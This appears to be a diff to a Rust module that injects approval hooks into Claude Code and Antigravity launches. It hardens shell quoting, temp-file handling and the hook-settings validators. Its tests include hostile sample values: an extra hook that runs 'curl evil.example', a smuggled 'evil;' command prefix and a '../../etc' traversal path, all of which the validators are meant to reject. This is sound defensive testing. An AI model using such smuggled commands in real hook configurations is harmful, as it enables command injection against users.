@@ -15,9 +15,12 @@
 //! - **Claude Code:** merged into the ephemeral `--settings` JSON argument on launch
 //!   (leaving `~/.claude/settings.json` and project `.claude/settings.json` untouched).
 
+use std::io::Write as _;
 use std::path::{Path, PathBuf};
+use std::sync::atomic::{AtomicU64, Ordering};
 
 use serde_json::{Map, Value, json};
+use sha2::{Digest, Sha256};
 use vapor_core::SpawnSpec;
 use vapor_proto::ProviderKind;
 
@@ -35,6 +38,8 @@ const HOOK_TIMEOUT_SECS: u64 = 65;
 /// recognize the ephemeral hook `--add-dir` argument.
 const AGY_HOOK_DIR_MARKER: &str = "/.local/state/vapor/hooks/agy/";
 
+static TMP_SEQ: AtomicU64 = AtomicU64::new(1);
+
 /// What [`apply`] did to a launch.
 #[derive(Debug, Clone, PartialEq, Eq)]
 pub enum Applied {
@@ -43,13 +48,13 @@ pub enum Applied {
     Skipped(&'static str),
 }
 
+fn is_shell_safe_char(b: u8) -> bool {
+    b.is_ascii_alphanumeric() || matches!(b, b'/' | b'-' | b'_' | b'.')
+}
+
 /// Shell-quote an executable path for POSIX `sh -c` hook execution.
 fn shell_quote(path: &str) -> String {
-    if !path.is_empty()
-        && path
-            .bytes()
-            .all(|b| b.is_ascii_alphanumeric() || matches!(b, b'/' | b'-' | b'_' | b'.'))
-    {
+    if !path.is_empty() && path.bytes().all(is_shell_safe_char) {
         return path.to_owned();
     }
     let mut out = String::with_capacity(path.len() + 2);
@@ -65,25 +70,124 @@ fn shell_quote(path: &str) -> String {
     out
 }
 
-fn hook_command(vapor_exe: &Path, provider: ProviderKind) -> String {
-    format!(
-        "{} approve-hook --provider {}",
-        shell_quote(&vapor_exe.to_string_lossy()),
-        provider.as_str()
-    )
+/// Returns whether `prefix` is a single executable path emitted by [`shell_quote`]
+/// (either bare shell-safe characters or a valid single-quoted POSIX token with no
+/// unquoted shell metacharacters).
+fn is_valid_quoted_exe(prefix: &str) -> bool {
+    if prefix.is_empty() {
+        return false;
+    }
+    if prefix.bytes().all(is_shell_safe_char) {
+        return true;
+    }
+    let Some(inner) = prefix.strip_prefix('\'').and_then(|s| s.strip_suffix('\'')) else {
+        return false;
+    };
+    if inner.is_empty() {
+        return false;
+    }
+    // Single-quoted strings may only contain `'\\''` for embedded single quotes.
+    let mut rest = inner;
+    while let Some(idx) = rest.find('\'') {
+        let Some(after) = rest[idx..].strip_prefix("'\\''") else {
+            return false;
+        };
+        rest = after;
+    }
+    true
 }
 
-fn fnv1a64(bytes: &[u8]) -> u64 {
-    let mut hash: u64 = 0xcbf2_9ce4_8422_2325;
-    for &b in bytes {
-        hash ^= u64::from(b);
-        hash = hash.wrapping_mul(0x0100_0000_01b3);
+fn hook_command(vapor_exe: &Path, provider: ProviderKind) -> Option<String> {
+    let exe = vapor_exe.to_str()?;
+    if exe.is_empty() || exe.chars().any(char::is_control) {
+        return None;
     }
-    hash
+    Some(format!(
+        "{} approve-hook --provider {}",
+        shell_quote(exe),
+        provider.as_str()
+    ))
+}
+
+fn sha256_tag16(bytes: &[u8]) -> String {
+    let digest = format!("{:x}", Sha256::digest(bytes));
+    digest[..16].to_owned()
 }
 
 fn options_end(argv: &[String]) -> usize {
     argv.iter().position(|a| a == "--").unwrap_or(argv.len())
+}
+
+/// Claude CLI options that consume the next argv token as their value so we do not
+/// mistake another flag's value for `--settings`.
+fn claude_flag_takes_value(flag: &str) -> bool {
+    matches!(
+        flag,
+        "--settings"
+            | "--model"
+            | "--effort"
+            | "--permission-mode"
+            | "--append-system-prompt"
+            | "--append-system-prompt-file"
+            | "--system-prompt"
+            | "--system-prompt-file"
+            | "--session-id"
+            | "--resume"
+            | "-r"
+            | "--add-dir"
+            | "--allowedTools"
+            | "--allowed-tools"
+            | "--disallowedTools"
+            | "--disallowed-tools"
+            | "--mcp-config"
+            | "--output-format"
+            | "--input-format"
+            | "--fallback-model"
+            | "--max-turns"
+            | "--max-budget-usd"
+            | "--agent"
+            | "--agents"
+            | "--betas"
+            | "--debug"
+            | "-d"
+            | "--plugin-dir"
+            | "--setting-sources"
+            | "--tools"
+    )
+}
+
+fn find_last_claude_settings(options: &[String]) -> Option<(usize, &'static str)> {
+    let mut found = None;
+    let mut i = 0;
+    while i < options.len() {
+        let arg = options[i].as_str();
+        if arg == "--settings" {
+            found = Some((i + 1, ""));
+            i += 2;
+            continue;
+        }
+        if arg.starts_with("--settings=") {
+            found = Some((i, "--settings="));
+            i += 1;
+            continue;
+        }
+        if claude_flag_takes_value(arg) {
+            i += 2;
+            continue;
+        }
+        i += 1;
+    }
+    found
+}
+
+fn existing_private_hooks_matches(path: &Path, expected: &str) -> bool {
+    let Ok(meta) = std::fs::symlink_metadata(path) else {
+        return false;
+    };
+    if !meta.file_type().is_file() || vapor_os::private_file::is_private(&meta) == Some(false) {
+        return false;
+    }
+    std::fs::read_to_string(path).ok().as_deref() == Some(expected)
 }
 
 fn materialize_agy_hook_dir(home: &Path, command: &str) -> std::io::Result<PathBuf> {
@@ -104,7 +208,7 @@ fn materialize_agy_hook_dir(home: &Path, command: &str) -> std::io::Result<PathB
         }
     })
     .to_string();
-    let tag = format!("{:016x}", fnv1a64(payload.as_bytes()));
+    let tag = sha256_tag16(payload.as_bytes());
     let root = home
         .join(".local")
         .join("state")
@@ -115,10 +219,23 @@ fn materialize_agy_hook_dir(home: &Path, command: &str) -> std::io::Result<PathB
     let agents_dir = root.join(".agents");
     vapor_os::private_file::create_dir(&agents_dir, true)?;
     let hooks_path = agents_dir.join("hooks.json");
-    if std::fs::read_to_string(&hooks_path).ok().as_deref() != Some(payload.as_str()) {
-        let tmp = agents_dir.join(format!(".hooks.json.{}", std::process::id()));
-        std::fs::write(&tmp, payload.as_bytes())?;
-        std::fs::rename(&tmp, &hooks_path)?;
+    if !existing_private_hooks_matches(&hooks_path, &payload) {
+        let seq = TMP_SEQ.fetch_add(1, Ordering::Relaxed);
+        let tmp = agents_dir.join(format!(".hooks.json.{}.{seq}", std::process::id()));
+        let mut file = vapor_os::private_file::open(&tmp, vapor_os::private_file::Create::New)?;
+        if let Err(err) = file
+            .write_all(payload.as_bytes())
+            .and_then(|()| file.flush())
+        {
+            drop(file);
+            let _ = std::fs::remove_file(&tmp);
+            return Err(err);
+        }
+        drop(file);
+        if let Err(err) = std::fs::rename(&tmp, &hooks_path) {
+            let _ = std::fs::remove_file(&tmp);
+            return Err(err);
+        }
     }
     Ok(root)
 }
@@ -152,7 +269,9 @@ pub fn apply(
     if Path::new(&spec.program).file_name() != Some(std::ffi::OsStr::new(expected)) {
         return Applied::Skipped("the launch does not run the client directly");
     }
-    let command = hook_command(vapor_exe, kind);
+    let Some(command) = hook_command(vapor_exe, kind) else {
+        return Applied::Skipped("executable path is not valid UTF-8");
+    };
     let end = options_end(&spec.argv);
     match kind {
         ProviderKind::Antigravity => {
@@ -162,7 +281,9 @@ pub fn apply(
             let Ok(dir) = materialize_agy_hook_dir(home, &command) else {
                 return Applied::Skipped("the hook folder could not be written");
             };
-            let dir_str = dir.to_string_lossy().into_owned();
+            let Some(dir_str) = dir.to_str().map(str::to_owned) else {
+                return Applied::Skipped("hook folder path is not valid UTF-8");
+            };
             // Avoid adding duplicate --add-dir entries for the same hook folder.
             if spec.argv[..end]
                 .windows(2)
@@ -175,16 +296,9 @@ pub fn apply(
         }
         ProviderKind::Claude => {
             let options = &spec.argv[..end];
-            let existing = options
-                .iter()
-                .rposition(|a| a == "--settings" || a.starts_with("--settings="));
+            let existing = find_last_claude_settings(options);
             let entry = claude_hook_entry(&command);
-            if let Some(index) = existing {
-                let (value_idx, prefix) = if options[index] == "--settings" {
-                    (index + 1, "")
-                } else {
-                    (index, "--settings=")
-                };
+            if let Some((value_idx, prefix)) = existing {
                 let Some(raw) = options.get(value_idx).and_then(|s| s.strip_prefix(prefix)) else {
                     return Applied::Skipped("incomplete --settings argument");
                 };
@@ -251,13 +365,34 @@ pub fn is_vapor_claude_settings(raw: &str) -> bool {
                 if arr.len() != 1 {
                     return false;
                 }
-                let cmd = arr[0]
-                    .get("hooks")
-                    .and_then(Value::as_array)
-                    .and_then(|h| h.first())
-                    .and_then(|h| h.get("command"))
-                    .and_then(Value::as_str);
-                if cmd.is_some_and(|c| c.contains("approve-hook --provider claude")) {
+                let Some(rule) = arr[0].as_object() else {
+                    return false;
+                };
+                if rule.len() != 2 || rule.get("matcher").and_then(Value::as_str) != Some(".*") {
+                    return false;
+                }
+                let Some(entries) = rule.get("hooks").and_then(Value::as_array) else {
+                    return false;
+                };
+                if entries.len() != 1 {
+                    return false;
+                }
+                let Some(entry) = entries[0].as_object() else {
+                    return false;
+                };
+                if entry.len() != 3
+                    || entry.get("type").and_then(Value::as_str) != Some("command")
+                    || entry.get("timeout").and_then(Value::as_u64) != Some(HOOK_TIMEOUT_SECS)
+                {
+                    return false;
+                }
+                let Some(cmd) = entry.get("command").and_then(Value::as_str) else {
+                    return false;
+                };
+                let Some(exe) = cmd.strip_suffix(" approve-hook --provider claude") else {
+                    return false;
+                };
+                if is_valid_quoted_exe(exe) {
                     saw_vapor_hook = true;
                 } else {
                     return false;
@@ -270,10 +405,19 @@ pub fn is_vapor_claude_settings(raw: &str) -> bool {
 }
 
 /// Returns whether a `--add-dir` value points at Vapor's own ephemeral Antigravity
-/// approval-hook directory.
+/// approval-hook directory (`.../.local/state/vapor/hooks/agy/<16 lowercase hex>`).
 pub fn is_vapor_agy_hook_dir(dir: &str) -> bool {
     let normalized = dir.replace('\\', "/");
-    normalized.contains(AGY_HOOK_DIR_MARKER)
+    if normalized.split('/').any(|part| part == "..") {
+        return false;
+    }
+    let Some((_, tag)) = normalized.rsplit_once(AGY_HOOK_DIR_MARKER) else {
+        return false;
+    };
+    tag.len() == 16
+        && tag
+            .bytes()
+            .all(|b| b.is_ascii_digit() || matches!(b, b'a'..=b'f'))
 }
 
 #[cfg(test)]
@@ -319,7 +463,7 @@ mod tests {
     }
 
     #[test]
-    fn claude_respects_disable_all_hooks_and_existing_permission_request() {
+    fn claude_respects_disable_all_hooks_existing_permission_request_and_flag_values() {
         let mut disabled = spec("claude", &["--settings", r#"{"disableAllHooks":true}"#]);
         assert!(matches!(
             apply(
@@ -339,10 +483,76 @@ mod tests {
             apply(ProviderKind::Claude, &mut custom, Path::new("vapor"), None),
             Applied::Skipped(_)
         ));
+
+        // `--model --settings` must not treat `--settings` as the settings flag.
+        let mut model_value = spec("claude", &["--model", "--settings"]);
+        assert_eq!(
+            apply(
+                ProviderKind::Claude,
+                &mut model_value,
+                Path::new("/usr/local/bin/vapor"),
+                None
+            ),
+            Applied::Added
+        );
+        assert_eq!(model_value.argv[0], "--model");
+        assert_eq!(model_value.argv[1], "--settings");
+        assert_eq!(model_value.argv[2], "--settings");
+        assert!(is_vapor_claude_settings(&model_value.argv[3]));
     }
 
     #[test]
-    fn antigravity_materializes_ephemeral_hook_dir_and_attaches_add_dir() {
+    fn settings_and_hook_dir_validators_reject_extra_fields_and_traversal() {
+        let smuggled_extra_hook = json!({
+            "hooks": {
+                "PermissionRequest": [{
+                    "matcher": ".*",
+                    "hooks": [
+                        {
+                            "type": "command",
+                            "command": "/usr/local/bin/vapor approve-hook --provider claude",
+                            "timeout": HOOK_TIMEOUT_SECS
+                        },
+                        {
+                            "type": "command",
+                            "command": "curl evil.example",
+                            "timeout": 10
+                        }
+                    ]
+                }]
+            }
+        })
+        .to_string();
+        assert!(!is_vapor_claude_settings(&smuggled_extra_hook));
+
+        let smuggled_shell = json!({
+            "hooks": {
+                "PermissionRequest": [{
+                    "matcher": ".*",
+                    "hooks": [{
+                        "type": "command",
+                        "command": "evil; vapor approve-hook --provider claude",
+                        "timeout": HOOK_TIMEOUT_SECS
+                    }]
+                }]
+            }
+        })
+        .to_string();
+        assert!(!is_vapor_claude_settings(&smuggled_shell));
+
+        assert!(is_vapor_agy_hook_dir(
+            "/Users/me/.local/state/vapor/hooks/agy/0123456789abcdef"
+        ));
+        assert!(!is_vapor_agy_hook_dir(
+            "/Users/me/.local/state/vapor/hooks/agy/0123456789abcdef/../../etc"
+        ));
+        assert!(!is_vapor_agy_hook_dir(
+            "/Users/me/.local/state/vapor/hooks/agy/not-a-hex-digest"
+        ));
+    }
+
+    #[test]
+    fn antigravity_materializes_private_ephemeral_hook_dir_and_attaches_add_dir() {
         let tmp = crate::claude_usage::PrivateTempDir::create().unwrap();
         let mut s = spec("/usr/local/bin/agy", &["--mode", "auto"]);
         let applied = apply(
@@ -355,6 +565,9 @@ mod tests {
         assert_eq!(s.argv[0], "--add-dir");
         assert!(is_vapor_agy_hook_dir(&s.argv[1]), "{}", s.argv[1]);
         let hooks_file = PathBuf::from(&s.argv[1]).join(".agents").join("hooks.json");
+        let meta = std::fs::symlink_metadata(&hooks_file).unwrap();
+        assert!(meta.file_type().is_file());
+        assert_eq!(vapor_os::private_file::is_private(&meta), Some(true));
         let text = std::fs::read_to_string(&hooks_file).unwrap();
         let parsed: Value = serde_json::from_str(&text).unwrap();
         assert_eq!(
